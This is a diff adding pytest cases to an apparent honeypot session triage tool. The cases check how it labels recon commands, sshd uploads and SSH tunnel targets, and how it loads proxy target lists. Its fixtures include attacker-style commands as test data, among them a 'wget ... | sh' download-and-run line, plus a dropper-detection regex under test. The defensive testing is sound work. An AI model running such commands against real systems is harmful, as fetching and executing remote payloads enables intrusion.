@@ -293,6 +293,7 @@ def test_report_runs_and_sanitizes_attacker_text(app):
     ("ps aux | head -10", False),
     ("uname -a", False),
     ("ls -la ./", False),
+    ("/bin/./uname -s -v -n -r -m", False),             # `./` mid-path is not "run ./file"
 ])
 def test_dropper_re(cmd, hit):
     assert bool(triage.DROPPER_RE.search(cmd)) is hit
@@ -455,3 +456,92 @@ def test_rebuild_with_codified_rules_is_stable(app):
     after = verdicts(app_dir)
     assert {s: (x["label"], x["q"], x["reasons"]) for s, x in before.items()} == \
            {s: (x["label"], x["q"], x["reasons"]) for s, x in after.items()}
+
+
+# --------------------------------------------------------------------------------------------
+# Second round (agent run of 2026-12-22): recon allowlist, exact proxy targets. The agent's broader
+# suggestions (any uname flags, any sshd upload from a Go client, any busy or public tunnel target)
+# were not adopted; the near-misses below pin that down.
+# --------------------------------------------------------------------------------------------
+NEW_RECON = ["/bin/./uname -s -v -n -r -m", "grep -c ^processor /proc/cpuinfo", "cat /proc/loadavg",
+             "id -un", "echo TEST", "cat /bin/echo"]
+NEW_SSHD = ["649bdd83", "fc6fa79f", "5a0ad9c6"]                          # same family?, unconfirmed
+
+
+def second_round():
+    L = []
+    for i, c in enumerate(NEW_RECON):
+        L += session(f"r2_{i}", [c], ip=f"198.51.100.{200 + i}")
+    L += session("r2_pair", ["/bin/./uname -s -v -n -r -m", "grep -c ^processor /proc/cpuinfo"])
+    L += session("r2_uname_other", ["/bin/./uname -a -o"])               # agent's regex would allow it
+    L += session("r2_uname_drop", ["/bin/./uname -s -v -n -r -m; wget http://203.0.113.9/a | sh"])
+    L += session("r2_grep_write", ["grep -c ^processor /proc/cpuinfo > /tmp/.c"])
+    L += session("r2_write_probe", ["echo -n test>/tmp/.config"])
+    for i, h in enumerate(NEW_SSHD):
+        L += session(f"r2_sshd{i}", uploads=[("sshd", h + "6" * 56)], ip=f"192.0.2.{160 + i}")
+    L += session("r2_sshd_repeat", uploads=[("sshd", NEW_SSHD[0] + "6" * 56)], ip="192.0.2.170")
+    for i in range(3):
+        L += session(f"r2_relay{i}", tunnels=[("192.0.2.118", 22)] * (i + 1), ip=f"203.0.113.{140 + i}")
+    L += session("r2_relay_smtp", tunnels=[("192.0.2.118", 25)])         # port 25: spam_relay as before
+    L += session("r2_relay_port", tunnels=[("192.0.2.118", 2222)])
+    L += session("r2_relay_cmd", ["uname -a"], tunnels=[("192.0.2.118", 22)])
+    L += session("r2_relay_mixed", tunnels=[("192.0.2.118", 22), ("198.51.100.9", 22)])
+    L += session("r2_gstatic", tunnels=[("www.gstatic.com", 443)])
+    L += session("r2_gstatic80", tunnels=[("www.gstatic.com", 80)])
+    L += session("r2_other_web", tunnels=[("example.com", 443)])        # no blanket "public web host" rule
+    return L
+
+
+def test_second_round_rules(app):
+    app_dir, logs = app
+    (app_dir / "data").mkdir()
+    (app_dir / "data" / "proxy_targets.txt").write_text("# reviewed relay targets\n192.0.2.118:22\nbad\n")
+    write(logs / "cowrie.json", second_round())
+    r = run(app_dir, logs)
+    assert "ignoring invalid proxy target 'bad'" in r.stderr
+    v = verdicts(app_dir)
+    lab = lambda s: (v[s]["label"], v[s]["kind"], v[s]["q"])  # noqa: E731
+
+    for i in range(len(NEW_RECON)):
+        assert lab(f"r2_{i}") == ("recon_single", "noise", 0), NEW_RECON[i]
+    assert lab("r2_pair") == ("recon_single", "noise", 0)
+    assert lab("r2_uname_other") == ("unclassified", "unknown", 1)
+    assert lab("r2_uname_drop") == ("dropper", "unknown", 1)
+    assert lab("r2_grep_write")[1] == lab("r2_write_probe")[1] == "unknown"
+    assert v["r2_grep_write"]["q"] == v["r2_write_probe"]["q"] == 1
+
+    for i, h in enumerate(NEW_SSHD):                                       # not go_sshd_upload until reviewed
+        assert lab(f"r2_sshd{i}") == ("upload", "unknown", 1)
+        assert v[f"r2_sshd{i}"]["reasons"] == ["first_seen_upload:" + (h + "6" * 56)[:16]]
+    assert lab("r2_sshd_repeat") == ("upload", "unknown", 0)
+
+    assert lab("r2_relay0") == ("proxy_abuse", "known_campaign", 1)       # first sighting of the target
+    assert v["r2_relay0"]["reasons"] == ["first_seen_tunnel:192.0.2.118:22"]
+    assert lab("r2_relay1") == lab("r2_relay2") == ("proxy_abuse", "known_campaign", 0)
+    assert lab("r2_relay_smtp") == ("spam_relay", "known_campaign", 1)
+    assert lab("r2_relay_port") == ("direct_tcpip", "unknown", 1)
+    assert lab("r2_relay_cmd")[1] == "unknown"
+    assert lab("r2_relay_mixed")[:2] == ("direct_tcpip", "unknown")
+    assert lab("r2_gstatic") == ("proxy_abuse", "known_campaign", 1)
+    assert lab("r2_gstatic80") == ("direct_tcpip", "unknown", 1)
+    assert lab("r2_other_web") == ("direct_tcpip", "unknown", 1)
+
+
+def test_relay_target_needs_the_local_list(app):
+    """Without data/proxy_targets.txt the repository alone names no third-party relay target."""
+    app_dir, logs = app
+    write(logs / "cowrie.json", session("x0", tunnels=[("192.0.2.118", 22)])
+          + session("x1", tunnels=[("192.0.2.118", 22)]))
+    run(app_dir, logs)
+    v = verdicts(app_dir)
+    assert (v["x0"]["label"], v["x0"]["q"]) == ("direct_tcpip", 1)
+    assert (v["x1"]["label"], v["x1"]["q"]) == ("direct_tcpip", 0)
+
+
+def test_load_proxy_targets(tmp_path):
+    f = tmp_path / "proxy_targets.txt"
+    f.write_text("192.0.2.118:22  # relay\nRelay.Example.NET:443\n\n:22\nhost:0\nhost:99999\nhost\na b:22\n*.example.com:80\n")
+    t = triage.load_proxy_targets(str(f))
+    assert t - triage.PROXY_CHECK_TARGETS == {("192.0.2.118", 22), ("relay.example.net", 443)}
+    assert triage.load_proxy_targets(str(tmp_path / "missing")) == triage.PROXY_CHECK_TARGETS
+    assert all(isinstance(p, int) for _h, p in t)
